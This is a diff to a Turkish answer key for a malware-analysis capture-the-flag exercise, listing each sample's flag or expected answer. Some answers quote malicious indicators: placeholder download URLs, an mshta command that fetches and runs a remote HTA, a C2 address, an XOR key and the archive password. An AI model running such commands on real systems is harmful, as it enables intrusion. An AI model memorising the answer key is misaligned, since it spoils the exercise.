@@ -27,6 +27,12 @@
 | `fidye_zincirleme` | `STMCTF{zincir_xor}` | Zincirleme XOR/toplama: her bayt önceki şifreli bayta bağlı |
 | `programsiz_png` | `STMCTF{yalniz_png}` | XOR (anahtar dosya başlığından hesaplandı). XOR anahtarı: s3cr3tK |
 
+## Electron uygulaması
+
+| Örnek | Flag | Nasıl bulundu? |
+|---|---|---|
+| `electron_asar.zip` | `STMCTF{electron_asar}` | `app.asar` içindeki `main.js` dosyasında duran openssl komutunun şifresini çöz (parola komutta yazıyor) |
+
 ## Rapor örnekleri (`rapor_ornekleri.zip`, parolası `infected`)
 
 Bunlarda (biri hariç) flag yok. `zararlilens_sonuc/zararli_raporu.txt` dosyasını okuyarak cevapla.
@@ -45,5 +51,6 @@ Bunlarda (biri hariç) flag yok. `zararlilens_sonuc/zararli_raporu.txt` dosyası
 | `fatura.vbs` | İndirdiği dosya? | `http://belge.example/fatura.exe` |
 | `fatura.doc` | Makro ne indiriyor? | `http://makro.example/yukle.exe` |
 | `fatura.pdf` | JavaScript içindeki adres? | `http://pdf.example/ek.docm` |
+| `silinmis_makro.doc` | Makronun okunur kodu silinmiş (VBA stomping). Hangi adresten ne indiriyor? | `http://komut.example:8080/adim2.txt` |
 | `fatura.lnk` | Kısayol ne çalıştırıyor? | `cmd.exe /c start mshta http://192.0.2.90/a.hta` |
 | `elf_ajan` | C2 adresi? Kendini hangi adla gizliyor? | `103.0.113.55:31337`, `[kworker/0:1]` |
